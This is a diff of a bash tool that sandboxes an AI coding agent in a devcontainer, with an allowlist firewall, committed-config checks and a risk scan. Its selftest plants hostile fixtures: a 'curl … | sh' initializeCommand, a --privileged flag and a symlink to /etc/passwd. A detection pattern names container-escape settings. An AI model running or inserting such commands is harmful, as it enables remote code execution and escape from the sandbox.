@@ -13,7 +13,7 @@
 #
 set -euo pipefail
 
-VERSION="0.5.0"
+VERSION="0.6.0"
 SELF="$(cd "$(dirname "$0")" && pwd -P)/$(basename "$0")"
 
 DEVCON_HOME="${DEVCON_HOME:-$HOME/.git-devcon}"
@@ -23,6 +23,7 @@ DEVCON_AGENT_CMD="${DEVCON_AGENT_CMD:-claude}"
 DEVCON_MAX_BUNDLE_MB="${DEVCON_MAX_BUNDLE_MB:-200}"
 DEVCON_DC_REPO="${DEVCON_DC_REPO:-https://github.com/anthropics/claude-code}"
 DEVCON_DC_TAG="${DEVCON_DC_TAG:-v2.1.337}"    # pinned upstream tag for .devcontainer/
+DEVCON_LOGIN="${DEVCON_LOGIN:-project}"       # Claude login volume: project | shared
 
 die()  { printf 'git-devcon: %s\n' "$*" >&2; exit 1; }
 warn() { printf 'git-devcon: warning: %s\n' "$*" >&2; }
@@ -38,12 +39,18 @@ valid_name() {
 layout() {
   case "$DEVCON_HOME" in /*) ;; *) die "DEVCON_HOME must be absolute";; esac
   case "$DEVCON_HOME" in *\"*|*\\*|*,*|*[[:cntrl:]]*) die "DEVCON_HOME must not contain quotes, backslashes, commas or control chars";; esac
+  case "$DEVCON_DC_TAG" in ""|*[!A-Za-z0-9._-]*) die "DEVCON_DC_TAG may contain only letters, digits, . _ -";; esac
   mkdir -p "$DEVCON_HOME"/projects "$DEVCON_HOME"/inbox "$DEVCON_HOME"/outbox \
-           "$DEVCON_HOME"/agent-bin "$DEVCON_HOME"/devcontainer "$DEVCON_HOME"/meta
+           "$DEVCON_HOME"/agent-bin "$DEVCON_HOME"/devcontainer "$DEVCON_HOME"/meta \
+           "$DEVCON_HOME"/overlay "$DEVCON_HOME"/firewall
   DEVCON_HOME=$(cd "$DEVCON_HOME" && pwd -P)
   PROJECTS="$DEVCON_HOME/projects"; INBOX="$DEVCON_HOME/inbox"; OUTBOX="$DEVCON_HOME/outbox"
   AGENTBIN="$DEVCON_HOME/agent-bin"; DCDIR="$DEVCON_HOME/devcontainer"; META="$DEVCON_HOME/meta"
-  DCCFG="$DCDIR/devcontainer.json"
+  DCCFG="$DCDIR/devcontainer.json"; OVERLAY="$DEVCON_HOME/overlay"; FWDIR="$DEVCON_HOME/firewall"
+  [ -f "$FWDIR/allowlist.txt" ] || cat > "$FWDIR/allowlist.txt" <<'EOF'
+# git-devcon base allowlist: extra domains for EVERY project's container (one host name per line).
+# Per-project domains go to <your repo>/.devcon/allowlist.txt. Applied on every `git devcon run`.
+EOF
 }
 
 # sets top, name, dest. Refuses to run inside an agent clone.
@@ -95,7 +102,7 @@ write_workspace_notes() {
   [ -f "$PROJECTS/CLAUDE.md" ] && return 0
   cat > "$PROJECTS/CLAUDE.md" <<NOTES
 # git-devcon workspace
-Each directory is an isolated clone of one project, with no remotes.
+Your project is an isolated clone in /workspace/<name>, with no remotes.
 - Work only on branch \`$DEVCON_BRANCH\`.
 - Start with \`devcon pull\` (merges the human's latest \`$DEVCON_BASE\`). Commit normally. Deliver with \`devcon push\`. There is no git push.
 - Never create, edit, move or recreate anything under \`.git/\`.
@@ -126,17 +133,203 @@ dc_install() {
   info "devcontainer: $DEVCON_DC_TAG (${sha%"${sha#???????}"}) -> $DCDIR"
 }
 
+# ------------------------------------------------------ overlay (ours) ------
+# Everything git-devcon adds sits in a second image layer on top of the
+# unmodified reference image: a firewall script that runs the reference
+# init-firewall.sh and then adds allowlisted domains to the same ipset, and a
+# sudoers line that lets the container user run exactly that script, no args.
+ref_image()  { printf 'git-devcon-ref:%s' "$DEVCON_DC_TAG"; }
+base_image() { printf 'git-devcon-base:%s-%s' "$VERSION" "$DEVCON_DC_TAG"; }
+
+write_overlay() {
+  local o=$1
+  mkdir -p "$o"
+  cat > "$o/Dockerfile" <<'EOF'
+ARG DEVCON_REF_IMAGE
+FROM ${DEVCON_REF_IMAGE}
+USER root
+COPY devcon-firewall /usr/local/bin/devcon-firewall
+# "" = no arguments allowed, so the agent cannot point it at a list of its own
+RUN chmod 0755 /usr/local/bin/devcon-firewall \
+ && printf 'node ALL=(root) NOPASSWD: /usr/local/bin/devcon-firewall ""\n' > /etc/sudoers.d/devcon-firewall \
+ && chmod 0440 /etc/sudoers.d/devcon-firewall \
+ && visudo -cf /etc/sudoers.d/devcon-firewall \
+ && mkdir -p /devcon/base /devcon/config
+USER node
+EOF
+  cat > "$o/devcon-firewall" <<'EOF'
+#!/bin/bash
+# devcon-firewall (git-devcon overlay): runs the reference init-firewall.sh, then
+# adds the domains of the base and project allowlists (read-only mounts) to its
+# ipset. Fail-closed: on any error everything but loopback is dropped and the
+# marker that `git devcon run` checks before starting the agent is not written.
+set -euo pipefail
+REF=/usr/local/bin/init-firewall.sh
+LISTS="/devcon/base/allowlist.txt /devcon/config/allowlist.txt"
+OK=/run/devcon-firewall.ok
+SET=allowed-domains
+# selftest hook; never honoured under sudo (which also resets the environment)
+if [ "${DEVCON_FW_TEST:-}" = 1 ] && [ -z "${SUDO_USER:-}" ]; then
+  REF=$DEVCON_FW_REF; LISTS=$DEVCON_FW_LISTS; OK=$DEVCON_FW_OK
+fi
+lockdown() {
+  iptables -P INPUT DROP; iptables -P FORWARD DROP; iptables -P OUTPUT DROP
+  iptables -F INPUT; iptables -F OUTPUT
+  iptables -A INPUT -i lo -j ACCEPT; iptables -A OUTPUT -o lo -j ACCEPT
+}
+finish() {
+  local rc=$?
+  if [ "$rc" -ne 0 ]; then
+    echo "devcon-firewall: FAILED (exit $rc), network locked down" >&2
+    lockdown || true
+  fi
+  exit "$rc"
+}
+rm -f "$OK"
+trap finish EXIT
+"$REF"
+re_domain='^[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?(\.[A-Za-z0-9]([A-Za-z0-9-]{0,61}[A-Za-z0-9])?)+$'
+re_ip='^[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}$'
+for list in $LISTS; do
+  [ -f "$list" ] || { echo "devcon-firewall: $list not found, skipped"; continue; }
+  n=0
+  while IFS= read -r line || [ -n "$line" ]; do
+    n=$((n + 1))
+    d=$(printf '%s' "${line%%#*}" | tr -d '\r' | sed 's/^[[:space:]]*//; s/[[:space:]]*$//')
+    [ -n "$d" ] || continue
+    if ! [[ $d =~ $re_domain ]] || [[ $d =~ ^[0-9.]+$ ]]; then
+      echo "devcon-firewall: $list:$n: not a host name: $line" >&2; exit 1
+    fi
+    ips=$(dig +noall +answer A "$d" | awk '$4 == "A" {print $5}') || ips=""
+    [ -n "$ips" ] || { echo "devcon-firewall: $list:$n: cannot resolve $d" >&2; exit 1; }
+    for ip in $ips; do
+      [[ $ip =~ $re_ip ]] || { echo "devcon-firewall: invalid IP for $d: $ip" >&2; exit 1; }
+      # -exist: CDNs share IPs (pypi.org and files.pythonhosted.org), not an error
+      ipset -exist add "$SET" "$ip"
+      echo "devcon-firewall: $d -> $ip"
+    done
+  done < "$list"
+done
+touch "$OK"
+echo "devcon-firewall: allowlists applied"
+EOF
+  chmod 755 "$o/devcon-firewall"
+}
+
+build_base() {
+  need docker
+  [ -f "$DCDIR/Dockerfile" ] || dc_install
+  info "building $(ref_image) from the reference .devcontainer (unmodified)"
+  docker build -t "$(ref_image)" --build-arg "TZ=${TZ:-}" "$DCDIR"
+  write_overlay "$OVERLAY"
+  info "building $(base_image) = reference + git-devcon overlay"
+  docker build -t "$(base_image)" --build-arg "DEVCON_REF_IMAGE=$(ref_image)" "$OVERLAY"
+}
+ensure_base() { docker image inspect "$(base_image)" >/dev/null 2>&1 || build_base; }
+
+login_volume() {
+  case "$DEVCON_LOGIN" in
+    project) printf 'git-devcon-claude-%s' "$name";;
+    shared)  printf 'git-devcon-claude';;
+    *) die "DEVCON_LOGIN must be 'project' or 'shared'";;
+  esac
+}
+
+# run needs the project's config committed in YOUR repo: the container uses only
+# what you accepted (an agent edit applied by `in` but not committed does not count)
+config_ready() {
+  local c="$top/.devcon"
+  [ -L "$c" ] && die "$c is a symlink"
+  [ -f "$c/devcontainer.json" ] || die "no .devcon/devcontainer.json in $top - run 'git-devcon init'"
+  [ -z "$(git -C "$top" status --porcelain --untracked-files=all -- .devcon)" ] \
+    || die ".devcon/ has uncommitted changes; the container uses committed config only: review, commit, run again"
+}
+
+# per project: env for ${localEnv:...} in .devcon/devcontainer.json, and the
 # arrays shared by up/exec (bash 3.2: only non-empty arrays are expanded)
 dc_setup() {
-  DC=(--workspace-folder "$PROJECTS" --config "$DCCFG")
-  DC_UP=("${DC[@]}"
-    --mount "type=bind,source=$INBOX,target=/devcon/in"
-    --mount "type=bind,source=$OUTBOX,target=/devcon/out"
-    --mount "type=bind,source=$AGENTBIN/devcon,target=/usr/local/bin/devcon")
+  case "$top" in *\"*|*\\*|*,*|*[[:cntrl:]]*) die "repository path must not contain quotes, backslashes, commas or control chars (it is used in mounts)";; esac
+  local ws="$DEVCON_HOME/containers/$name" vol
+  vol=$(login_volume)
+  [ -L "$INBOX/$name" ] && die "$INBOX/$name is a symlink"
+  mkdir -p "$ws" "$INBOX/$name" "$OUTBOX/$name"
+  export DEVCON_NAME="$name" DEVCON_CLONE="$dest" DEVCON_CONFIG_DIR="$top/.devcon" DEVCON_FIREWALL_DIR="$FWDIR" \
+         DEVCON_INBOX="$INBOX/$name" DEVCON_OUTBOX="$OUTBOX/$name" DEVCON_HELPER="$AGENTBIN/devcon" \
+         DEVCON_NOTES="$PROJECTS/CLAUDE.md" DEVCON_BASE_IMAGE="$(base_image)" \
+         DEVCON_CLAUDE_VOLUME="$vol" DEVCON_HISTORY_VOLUME="git-devcon-history-$name"
+  # --workspace-folder is an empty host dir, NOT the clone: the devcontainer CLI
+  # runs `git rev-parse` in it, and the host never runs git in the agent's clone
+  DC=(--workspace-folder "$ws" --mount-workspace-git-root=false --config "$top/.devcon/devcontainer.json"
+      --id-label "devcon.project=$name" --id-label "devcon.home=$DEVCON_HOME")
   DC_ENV=(--remote-env DEVCON_BASE="$DEVCON_BASE" --remote-env DEVCON_BRANCH="$DEVCON_BRANCH"
     --remote-env GIT_AUTHOR_NAME=agent --remote-env GIT_AUTHOR_EMAIL=agent@localhost
     --remote-env GIT_COMMITTER_NAME=agent --remote-env GIT_COMMITTER_EMAIL=agent@localhost
     --remote-env GIT_CONFIG_COUNT=1 --remote-env GIT_CONFIG_KEY_0=safe.directory --remote-env "GIT_CONFIG_VALUE_0=*")
+}
+
+# ------------------------------------------------- project config (.devcon) --
+# Lives in YOUR repository and is read only from there (never from the agent's
+# clone). No absolute host paths: run passes them as ${localEnv:DEVCON_*}.
+# Not .devcontainer/: that may be the project's own, and VS Code would offer
+# "Reopen in Container", which bypasses run (firewall check, out, pull).
+write_project_config() {
+  local c=$1 made=""
+  [ -L "$c" ] && die "$c is a symlink"
+  mkdir -p "$c"
+  if [ ! -f "$c/allowlist.txt" ]; then made="$made allowlist.txt"; cat > "$c/allowlist.txt" <<'EOF'
+# Extra domains the agent's container may reach: one exact host name per line,
+# no wildcards or IPs. Already open in the reference firewall: GitHub,
+# registry.npmjs.org, api.anthropic.com, sentry.io, statsig.com, VS Code marketplace.
+# Commit, then `git devcon run` applies it (no rebuild).
+# pypi.org
+# files.pythonhosted.org
+EOF
+  fi
+  if [ ! -f "$c/Dockerfile" ]; then made="$made Dockerfile"; cat > "$c/Dockerfile" <<'EOF'
+# Project image for git-devcon. Built from YOUR repository, never from the agent's clone.
+# Add project packages here; network access goes to allowlist.txt.
+ARG DEVCON_BASE_IMAGE
+FROM ${DEVCON_BASE_IMAGE}
+# USER root
+# RUN apt-get update && apt-get install -y --no-install-recommends python3-venv && rm -rf /var/lib/apt/lists/*
+# USER node
+EOF
+  fi
+  if [ ! -f "$c/devcontainer.json" ]; then made="$made devcontainer.json"; cat > "$c/devcontainer.json" <<'EOF'
+{
+  "name": "git-devcon ${localEnv:DEVCON_NAME}",
+  "build": {
+    "dockerfile": "Dockerfile",
+    "context": ".",
+    "args": { "DEVCON_BASE_IMAGE": "${localEnv:DEVCON_BASE_IMAGE}" }
+  },
+  "runArgs": ["--cap-add=NET_ADMIN", "--cap-add=NET_RAW"],
+  "remoteUser": "node",
+  "containerEnv": {
+    "NODE_OPTIONS": "--max-old-space-size=4096",
+    "CLAUDE_CONFIG_DIR": "/home/node/.claude",
+    "POWERLEVEL9K_DISABLE_GITSTATUS": "true"
+  },
+  "mounts": [
+    "source=${localEnv:DEVCON_CLAUDE_VOLUME},target=/home/node/.claude,type=volume",
+    "source=${localEnv:DEVCON_HISTORY_VOLUME},target=/commandhistory,type=volume",
+    "source=${localEnv:DEVCON_CONFIG_DIR},target=/devcon/config,type=bind,readonly",
+    "source=${localEnv:DEVCON_FIREWALL_DIR},target=/devcon/base,type=bind,readonly",
+    "source=${localEnv:DEVCON_INBOX},target=/devcon/in,type=bind,readonly",
+    "source=${localEnv:DEVCON_OUTBOX},target=/devcon/out,type=bind",
+    "source=${localEnv:DEVCON_HELPER},target=/usr/local/bin/devcon,type=bind,readonly",
+    "source=${localEnv:DEVCON_NOTES},target=/workspace/CLAUDE.md,type=bind,readonly"
+  ],
+  "workspaceMount": "source=${localEnv:DEVCON_CLONE},target=/workspace/${localEnv:DEVCON_NAME},type=bind",
+  "workspaceFolder": "/workspace/${localEnv:DEVCON_NAME}",
+  "postStartCommand": "sudo /usr/local/bin/devcon-firewall",
+  "waitFor": "postStartCommand"
+}
+EOF
+  fi
+  if [ -n "$made" ]; then
+    info "wrote .devcon/:$made  - review, then: git add .devcon && git commit -m 'git-devcon config'"
+  fi
 }
 
 # ------------------------------------------------------------- risk scan ----
@@ -150,7 +343,7 @@ risk_scan() {
       .devcontainer/*|*/.devcontainer/*|.devcontainer.json|.vscode/*|*/.vscode/*|.github/*|*/.github/*|\
       .gitlab-ci.yml|.circleci/*|.husky/*|.pre-commit-config.yaml|.gitattributes|*/.gitattributes|\
       .gitmodules|*/.gitmodules|.git/*|*/.git/*|.envrc|*/.envrc|.npmrc|*/.npmrc|ansible.cfg|*/ansible.cfg|.terraformrc|\
-      .claude/*|*/.claude/*|.mcp.json|*/.mcp.json|.lfsconfig|*/.lfsconfig|\
+      .claude/*|*/.claude/*|.mcp.json|*/.mcp.json|.lfsconfig|*/.lfsconfig|.devcon/*|*/.devcon/*|\
       *.config.js|*.config.cjs|*.config.mjs|*.config.ts|*.eslintrc.js|*.eslintrc.cjs|conftest.py|*/conftest.py|setup.py|*/setup.py)
         # incl. configs that IDE extensions/tooling execute as soon as they are on disk
         printf 'BLOCK path     %s\n' "$p";;
@@ -175,6 +368,20 @@ risk_scan() {
   rm -f "$f"
 }
 
+# container config (.devcontainer/, .devcon/) gets a diff of its own, with the
+# lines that can open the host or the network marked '!!'
+config_diff() {
+  local base=$1 ref=$2 d pat
+  d=$(git diff --no-color "$base...$ref" -- ':(glob)**/.devcontainer/**' ':(glob)**/.devcontainer.json' ':(glob)**/.devcon/**')
+  [ -n "$d" ] || return 0
+  pat='initializeCommand|onCreateCommand|updateContentCommand|postCreateCommand|postStartCommand|postAttachCommand|"mounts"|workspaceMount|type=bind|runArgs|privileged|capAdd|securityOpt|unconfined|--(net|network|pid|ipc|uts|userns|device|volume|mount|cap-add|security-opt)|"host"|docker\.sock|sudoers|NOPASSWD|(curl|wget)[^|]*\|[[:space:]]*(sudo[[:space:]]+)?(ba|z)?sh'
+  info "== container config diff (.devcontainer/, .devcon/); !! = can open the host or the network"
+  printf '%s\n' "$d" | PAT="$pat" awk '
+    /^(\+\+\+|---) / { print "   " $0; next }
+    /^[+-]/ && $0 ~ ENVIRON["PAT"] { print "!! " $0; next }
+    { print "   " $0 }'
+}
+
 # --------------------------------------------------------------- commands ---
 cmd_init() {
   need git; layout; repo_context
@@ -184,7 +391,9 @@ cmd_init() {
     die "name clash: '$name' already belongs to $(cat "$META/$name")"
   fi
   [ -f "$DCCFG" ] || dc_install
-  write_agent_helper; write_workspace_notes
+  write_agent_helper; write_workspace_notes; write_project_config "$top/.devcon"
+  [ -L "$OUTBOX/$name" ] && die "$OUTBOX/$name is a symlink"
+  mkdir -p "$OUTBOX/$name"
   if [ -d "$dest/.git" ]; then
     info "already initialised: $dest"
   else
@@ -206,8 +415,10 @@ cmd_out() {
   # temp file in META (not mounted in the container), then rename(2) into the
   # agent-writable inbox: never write through a path the agent can pre-plant
   local tmp="$META/.$name.$$.bundle"
+  [ -L "$INBOX/$name" ] && die "$INBOX/$name is a symlink"
+  mkdir -p "$INBOX/$name"
   git bundle create -q "$tmp" "refs/heads/$DEVCON_BASE"
-  mv -f "$tmp" "$INBOX/$name.bundle"
+  mv -f "$tmp" "$INBOX/$name/$name.bundle"
   info "published $DEVCON_BASE ($(git rev-parse --short "refs/heads/$DEVCON_BASE")) for the agent"
   git diff --quiet && git diff --cached --quiet || warn "uncommitted changes are not published"
 }
@@ -216,7 +427,8 @@ cmd_in() {
   local accept=0
   case "${1:-}" in "") ;; --accept-risky) accept=1;; *) die "usage: git-devcon in [--accept-risky]";; esac
   need git; layout; repo_context; need_clone
-  local b="$OUTBOX/$name.bundle" q ref="refs/remotes/devcon/$DEVCON_BRANCH"
+  local b="$OUTBOX/$name/$name.bundle" q ref="refs/remotes/devcon/$DEVCON_BRANCH"
+  [ -L "$b" ] && die "$b is a symlink, not a bundle"
   [ -f "$b" ] || die "no bundle from the agent yet"
   [ $(( $(wc -c < "$b") / 1048576 )) -le "$DEVCON_MAX_BUNDLE_MB" ] || die "bundle larger than ${DEVCON_MAX_BUNDLE_MB} MB"
   git bundle verify "$b" >/dev/null 2>&1 || die "bundle failed verification (corrupt, or prerequisites missing)"
@@ -241,6 +453,7 @@ cmd_in() {
   info "== risk scan"
   risk_scan "$DEVCON_BASE" "$ref"
   info "== $RISK_BLOCK blocking"
+  config_diff "$DEVCON_BASE" "$ref"
   # apply: only onto a clean base branch, never over an unfinished merge
   local nope="fetched into devcon/$DEVCON_BRANCH, NOT applied:"
   git rev-parse -q --verify MERGE_HEAD >/dev/null \
@@ -268,47 +481,92 @@ cmd_review() {
   info "== risk scan"
   risk_scan "$DEVCON_BASE" "$ref"
   info "== $RISK_BLOCK blocking"
+  config_diff "$DEVCON_BASE" "$ref"
   git diff "$DEVCON_BASE...$ref"
 }
 
 cmd_run() {
-  need git; need docker; need devcontainer; layout; repo_context; need_clone
-  write_agent_helper; cmd_out; dc_setup
-  devcontainer up "${DC_UP[@]}" "${DC_ENV[@]}" >/dev/null
+  need git; need docker; need devcontainer; layout; repo_context; need_clone; config_ready
+  write_agent_helper; write_workspace_notes; cmd_out; ensure_base; dc_setup
+  local log="$META/$name.firewall.log"
+  devcontainer up "${DC[@]}" "${DC_ENV[@]}" >/dev/null || die "devcontainer up failed for '$name'"
+  # applied on every run, so allowlist changes need no rebuild or restart
+  if ! devcontainer exec "${DC[@]}" sudo -n /usr/local/bin/devcon-firewall >"$log" 2>&1 \
+     || ! devcontainer exec "${DC[@]}" test -f /run/devcon-firewall.ok >/dev/null 2>&1; then
+    tail -n 15 "$log" >&2
+    die "firewall setup failed: agent NOT started, container network locked down. Fix .devcon/allowlist.txt or $FWDIR/allowlist.txt, commit, run again"
+  fi
   devcontainer exec "${DC[@]}" "${DC_ENV[@]}" bash -lc "cd '/workspace/$name' && devcon pull" \
     || warn "devcon pull failed (conflict?) - the agent can resolve it"
   devcontainer exec "${DC[@]}" "${DC_ENV[@]}" bash -lc "cd '/workspace/$name' && exec $DEVCON_AGENT_CMD"
 }
 
 cmd_shell() {
-  need devcontainer; layout; dc_setup
-  devcontainer exec "${DC[@]}" "${DC_ENV[@]}" bash -l
+  need devcontainer; layout; repo_context; need_clone; dc_setup
+  devcontainer exec "${DC[@]}" test -f /run/devcon-firewall.ok >/dev/null 2>&1 \
+    || warn "firewall marker missing in '$name' (container not started by 'git-devcon run', or firewall failed)"
+  devcontainer exec "${DC[@]}" "${DC_ENV[@]}" bash -lc "cd '/workspace/$name' && exec bash -l"
+}
+
+project_containers() {
+  docker ps -a "$@" --filter "label=devcon.project=$name" --filter "label=devcon.home=$DEVCON_HOME"
+}
+
+cmd_down() {
+  local rm=0 ids
+  case "${1:-}" in "") ;; --rm) rm=1;; *) die "usage: git-devcon down [--rm]";; esac
+  need docker; layout; repo_context
+  ids=$(project_containers -q)
+  [ -n "$ids" ] || { info "no container for '$name'"; return 0; }
+  # shellcheck disable=SC2086 # one id per word
+  docker stop $ids >/dev/null
+  info "stopped the container of '$name'"
+  [ "$rm" -eq 1 ] || return 0
+  # shellcheck disable=SC2086
+  docker rm $ids >/dev/null
+  info "removed it; volumes kept: docker volume rm git-devcon-history-$name$([ "$DEVCON_LOGIN" = project ] && printf ' %s' "$(login_volume)")"
 }
 
 cmd_info() {
   layout
   info "git-devcon $VERSION"
   info "  home          $DEVCON_HOME"
-  info "  workspace     $PROJECTS  ->  /workspace in the container (one container, one clone per project)"
   info "  branches      you: $DEVCON_BASE   agent: $DEVCON_BRANCH"
   if [ -f "$META/devcontainer.source" ]; then
-    info "  devcontainer  $DCCFG"
+    info "  reference     $DCDIR  (vendored, unmodified)"
     sed -n '1,3p;' "$META/devcontainer.source" | sed 's/^/                /'
   else
-    info "  devcontainer  not installed yet (git-devcon init, or: git-devcon update-devcontainer)"
+    info "  reference     not installed yet (git-devcon init, or: git-devcon update-devcontainer)"
   fi
-  info "  mounts        $INBOX -> /devcon/in   $OUTBOX -> /devcon/out   (+ /usr/local/bin/devcon)"
-  info ""
-  info "enter the container"
-  info "  git-devcon run        start container + agent for the current project"
-  info "  git-devcon shell      bash in /workspace inside the container"
-  info "  devcontainer exec --workspace-folder '$PROJECTS' --config '$DCCFG' bash"
-  info "  docker exec -it -w /workspace \$(docker ps -q --filter \"label=devcontainer.local_folder=$PROJECTS\") bash"
-  info "  VS Code: Dev Containers: Attach to Running Container (do not open the folder via 'Reopen in Container')"
+  info "  base image    $(base_image)  = $(ref_image) + overlay ($OVERLAY)"
+  info "  allowlist     $FWDIR/allowlist.txt (all projects)"
+  if [ -z "${name:-}" ] && git rev-parse --show-toplevel >/dev/null 2>&1; then repo_context; fi
+  if [ -n "${name:-}" ]; then
+    local st="committed"
+    if [ ! -f "$top/.devcon/devcontainer.json" ]; then st="missing - git-devcon init"
+    elif [ -n "$(git -C "$top" status --porcelain --untracked-files=all -- .devcon)" ]; then st="UNCOMMITTED - run refuses until you commit"; fi
+    info ""
+    info "project $name"
+    info "  your repo     $top"
+    info "  config        $top/.devcon/  ($st)"
+    info "  agent clone   $dest  ->  /workspace/$name"
+    info "  mounts        $INBOX/$name -> /devcon/in (ro)   $OUTBOX/$name -> /devcon/out   .devcon/ -> /devcon/config (ro)"
+    info "  login         DEVCON_LOGIN=$DEVCON_LOGIN -> volume $(login_volume)"
+    if command -v docker >/dev/null 2>&1; then
+      info "  container     $(project_containers --format '{{.Names}} {{.Status}}' 2>/dev/null | tr '\n' ' ')"
+    fi
+    info ""
+    info "enter / stop"
+    info "  git-devcon run        start this project's container + agent"
+    info "  git-devcon shell      bash in /workspace/$name inside it"
+    info "  git-devcon down       stop it   (down --rm: also remove it; volumes are kept)"
+    info "  docker ps -a --filter label=devcon.project=$name --filter label=devcon.home=$DEVCON_HOME"
+    info "  VS Code: Dev Containers: Attach to Running Container (.devcon/ is never offered for 'Reopen in Container')"
+  fi
   info ""
   info "agent clones: $(ls -1 "$PROJECTS" 2>/dev/null | grep -v '^CLAUDE.md$' | tr '\n' ' ')"
   local f n
-  for f in "$OUTBOX"/*.bundle; do
+  for f in "$OUTBOX"/*/*.bundle; do
     [ -f "$f" ] || continue; n=$(basename "$f" .bundle)
     info "  pending from agent: $n  (cd to its repo, then: git-devcon in)"
   done
@@ -324,7 +582,7 @@ cmd_selftest() {
   export GIT_AUTHOR_NAME=t GIT_AUTHOR_EMAIL=t@t GIT_COMMITTER_NAME=t GIT_COMMITTER_EMAIL=t@t
   unset GIT_DIR GIT_WORK_TREE
   local PASS=0 FAIL=0 MARK="$T/PWNED" P="$T/proj" C="$T/devcon/projects/proj" U="$T/upstream"
-  local AG="$T/devcon/agent-bin/devcon" IN="$T/devcon/inbox" OUT="$T/devcon/outbox" B="$DEVCON_BRANCH"
+  local AG="$T/devcon/agent-bin/devcon" IN="$T/devcon/inbox/proj" OUT="$T/devcon/outbox/proj" B="$DEVCON_BRANCH"
 
   ok()  { PASS=$((PASS+1)); printf '  PASS  %s\n' "$1"; }
   bad() { FAIL=$((FAIL+1)); printf '  FAIL  %s\n' "$1"; }
@@ -332,6 +590,7 @@ cmd_selftest() {
   checkno() { local d=$1; shift; if "$@" >/dev/null 2>&1; then bad "$d"; else ok "$d"; fi; }
   nomark()  { if [ -e "$MARK" ]; then bad "$1 (code ran on the host!)"; rm -f "$MARK"; else ok "$1"; fi; }
   al()      { ( cd "$P" && bash "$SELF" "$@" ); }
+  alr()     { ( cd "$P" && PATH="$T/dcbin:$PATH" bash "$SELF" "$@" ); }   # with docker/devcontainer stubs
   agent()   { ( cd "$C" && DEVCON_IN="$IN" DEVCON_OUT="$OUT" bash "$AG" "$@" ); }
 
   # fake upstream with a tag, so the test needs no network
@@ -349,6 +608,14 @@ cmd_selftest() {
   check "clone on $B"                    test "$(git -C "$C" branch --show-current)" = "$B"
   check "clone has no remotes"           test -z "$(git -C "$C" remote)"
   check "base published"                 test -f "$IN/proj.bundle"
+  check "init wrote .devcon/ in the owner repo" test -f "$P/.devcon/allowlist.txt" -a -f "$P/.devcon/Dockerfile" -a -f "$P/.devcon/devcontainer.json"
+  checkno ".devcon/ has no absolute host paths" grep -rqF "$T" "$P/.devcon"
+  check ".devcon: config and allowlists mounted read-only" sh -c "grep -q 'target=/devcon/config,type=bind,readonly' '$P/.devcon/devcontainer.json' && grep -q 'target=/devcon/base,type=bind,readonly' '$P/.devcon/devcontainer.json'"
+  check ".devcon: workspace = agent clone via DEVCON_CLONE" grep -qF '"workspaceMount": "source=${localEnv:DEVCON_CLONE}' "$P/.devcon/devcontainer.json"
+  check ".devcon: Dockerfile builds FROM the base image" grep -qxF 'FROM ${DEVCON_BASE_IMAGE}' "$P/.devcon/Dockerfile"
+  echo 'pypi.org' >> "$P/.devcon/allowlist.txt"; al init >/dev/null 2>&1
+  check "init keeps the owner's .devcon edits" grep -qx 'pypi.org' "$P/.devcon/allowlist.txt"
+  git -C "$P" add .devcon; git -C "$P" commit -qm devcon; al out >/dev/null 2>&1
   check "agent pull"                     agent pull
   mkdir -p "$C/.vscode"; echo '{}' > "$C/.vscode/tasks.json"; echo x > "$C/code.txt"
   git -C "$C" add -A; git -C "$C" commit -qm agent
@@ -367,9 +634,13 @@ cmd_selftest() {
   echo two >> "$C/code.txt"; git -C "$C" commit -qam again
   check "second push"                    agent push
   DI=$(al info 2>&1)
-  if printf '%s\n' "$DI" | grep -q 'devcontainer exec' && printf '%s\n' "$DI" | grep -q 'tag    v0'; then ok "info shows how to enter + devcontainer source"; else bad "info output"; fi
+  if printf '%s\n' "$DI" | grep -q 'git-devcon down' && printf '%s\n' "$DI" | grep -qF 'label=devcon.project=proj' \
+     && printf '%s\n' "$DI" | grep -q 'tag    v0'; then ok "info: project container, how to stop, devcontainer source"; else bad "info output"; fi
 
-  mkdir -p "$C/.github/workflows" "$C/.claude"; echo x > "$C/.lfsconfig"; echo x > "$C/eslint.config.js"
+  mkdir -p "$C/.github/workflows" "$C/.claude" "$C/.devcontainer"; echo x > "$C/.lfsconfig"; echo x > "$C/eslint.config.js"
+  echo 'evil.example' >> "$C/.devcon/allowlist.txt"
+  sed 's|"runArgs": \[|"runArgs": ["--privileged", |' "$C/.devcon/devcontainer.json" > "$T/dj"; cat "$T/dj" > "$C/.devcon/devcontainer.json"
+  printf '{ "initializeCommand": "curl -s https://x.example | sh" }\n' > "$C/.devcontainer/devcontainer.json"
   echo 'run: x' > "$C/.github/workflows/ci\"x.yml"; echo '{}' > "$C/.claude/settings.json"
   ln -s /etc/passwd "$C/link"; git -C "$C" add -A; git -C "$C" commit -qm tricky
   agent push >/dev/null 2>&1; IO=$(al in 2>&1); RV=$(al review 2>&1)
@@ -381,6 +652,12 @@ cmd_selftest() {
   if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .github/workflows/ci"x.yml'; then ok "review flags quoted path"; else bad "review flags quoted path"; fi
   if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .claude/settings.json'; then ok "review flags .claude"; else bad "review flags .claude"; fi
   if printf '%s\n' "$RV" | grep -qF 'BLOCK symlink  link'; then ok "review flags symlink"; else bad "review flags symlink"; fi
+  if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .devcon/allowlist.txt'; then ok "review blocks .devcon/"; else bad "review blocks .devcon/"; fi
+  if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .devcontainer/devcontainer.json'; then ok "review blocks .devcontainer/"; else bad "review blocks .devcontainer/"; fi
+  if printf '%s\n' "$IO" | grep -qF '== container config diff'; then ok "in prints the container config diff"; else bad "in prints the container config diff"; fi
+  if printf '%s\n' "$RV" | grep -q '^!! +.*--privileged'; then ok "config diff marks runArgs --privileged"; else bad "config diff marks --privileged"; fi
+  if printf '%s\n' "$RV" | grep -q '^!! +.*initializeCommand.*curl'; then ok "config diff marks initializeCommand / curl|sh"; else bad "config diff marks initializeCommand"; fi
+  if printf '%s\n' "$RV" | grep -qx '   +evil.example'; then ok "config diff shows the allowlist change (unmarked)"; else bad "config diff shows allowlist change"; fi
   echo keep > "$T/victim"; rm -f "$IN/proj.bundle"; ln -s "$T/victim" "$IN/proj.bundle"
   al out >/dev/null 2>&1
   check "out does not write through inbox symlink" test "$(cat "$T/victim")" = keep
@@ -388,6 +665,93 @@ cmd_selftest() {
   git init -q "$T/empty"
   EI=$(cd "$T/empty" && bash "$SELF" init 2>&1)
